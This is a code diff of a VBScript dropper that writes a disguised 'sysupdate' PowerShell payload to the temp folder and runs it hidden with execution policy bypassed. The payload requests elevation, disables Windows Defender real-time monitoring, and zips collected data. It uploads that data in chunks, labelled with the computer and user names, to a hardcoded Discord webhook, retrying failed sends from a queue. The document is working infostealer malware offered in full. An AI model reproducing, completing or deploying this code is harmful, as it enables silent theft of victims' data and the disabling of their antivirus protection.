@@ -5,7 +5,7 @@ Dim WEBHOOK
 WEBHOOK = "https://discord.com/api/webhooks/1563972702036041871/bRpzf_cIPICCmDhp2BjJ9MSD7K1kX1Y722R-2-PvY0wpX02V-W-FXN1XaajaHUTbvDkT"
 ' ==========================================
 
-Dim WshShell, fso, TmpDir, Ps1Path, PsCode, Stream
+Dim WshShell, fso, TmpDir, Ps1Path, Base64, PsCode, i, Bytes, Bin, Stream
 Set WshShell = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
@@ -13,6 +13,7 @@ Randomize
 TmpDir = WshShell.ExpandEnvironmentStrings("%TEMP%")
 Ps1Path = TmpDir & "\sysupdate_" & Int(Rnd * 100000) & ".ps1"
 
+' --- PowerShell payload ---
 PsCode = "$ErrorActionPreference='SilentlyContinue'" & vbCrLf & _
 "$Webhook='" & WEBHOOK & "'" & vbCrLf & _
 "$MaxChunkMB=7" & vbCrLf & _
@@ -22,7 +23,7 @@ PsCode = "$ErrorActionPreference='SilentlyContinue'" & vbCrLf & _
 "$TmpOut=Join-Path $env:TEMP ('rc_'+ (Get-Random))" & vbCrLf & _
 "New-Item -ItemType Directory -Path $TmpOut -Force | Out-Null" & vbCrLf & _
 "$isAdmin=([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)" & vbCrLf & _
-"if(-not $isAdmin){try{Start-Process powershell -Verb RunAs -WindowStyle Hidden -ArgumentList '-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"';exit}catch{}}" & vbCrLf & _
+"if(-not $isAdmin){try{Start-Process powershell -Verb RunAs -WindowStyle Hidden -ArgumentList ""-NoProfile -ExecutionPolicy Bypass -File `""$PSCommandPath`"""";exit}catch{}}" & vbCrLf & _
 "if($isAdmin){" & vbCrLf & _
 "try{" & vbCrLf & _
 "Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue;" & vbCrLf & _
@@ -65,6 +66,7 @@ PsCode = "$ErrorActionPreference='SilentlyContinue'" & vbCrLf & _
 "if($Webhook -match 'REPLACE_ME'){}else{$sizeMB=[math]::Round((Get-Item $zip).Length/1MB,2);if($sizeMB -le $MaxChunkMB){$ok=Send-Chunk -FilePath $zip;if(-not $ok){Add-Content (Join-Path $OutDir 'queue.txt') $zip}}else{$parts=Split-Path -LeafBase $zip;$cd=Join-Path $env:TEMP ('chunk_'+(Get-Random));New-Item -ItemType Directory -Path $cd -Force|Out-Null;$bytes=[System.IO.File]::ReadAllBytes($zip);$cb=$MaxChunkMB*1MB;$idx=0;$allOk=$true;for($off=0;$off -lt $bytes.Length;$off+=$cb){$idx++;$len=[Math]::Min($cb,$bytes.Length-$off);$slice=$bytes[$off..($off+$len-1)];$cf=Join-Path $cd ('{0}.part{1:00}' -f $parts,$idx);[System.IO.File]::WriteAllBytes($cf,$slice);$cap='Part '+$idx+' | '+$env:COMPUTERNAME+' | '+$env:USERNAME+' | '+$zipName;$ok=Send-Chunk -FilePath $cf -ContentText $cap;if(-not $ok){$ok=Send-Chunk -FilePath $cf};if(-not $ok){$allOk=$false}};if(-not $allOk){Add-Content (Join-Path $OutDir 'queue.txt') $zip};Remove-Item $cd -Recurse -Force -ErrorAction SilentlyContinue}}" & vbCrLf & _
 "$qf=Join-Path $OutDir 'queue.txt';if(Test-Path $qf){$pending=Get-Content $qf|Where-Object{$_ -and (Test-Path $_)};foreach($f in $pending){if($Webhook -notmatch 'REPLACE_ME'){$ok=Send-Chunk -FilePath $f;if($ok){Remove-Item $f -Force -ErrorAction SilentlyContinue;((Get-Content $qf)|Where-Object{$_ -ne $f})|Set-Content $qf -Encoding utf8}}}}}"
 
+' --- write ps1 with UTF8 BOM ---
 Set Stream = CreateObject("ADODB.Stream")
 Stream.Type = 2
 Stream.Charset = "utf-8"
@@ -73,4 +75,5 @@ Stream.WriteText PsCode
 Stream.SaveToFile Ps1Path, 2
 Stream.Close
 
+' --- run hidden ---
 WshShell.Run "powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File """ & Ps1Path & """", 0, False
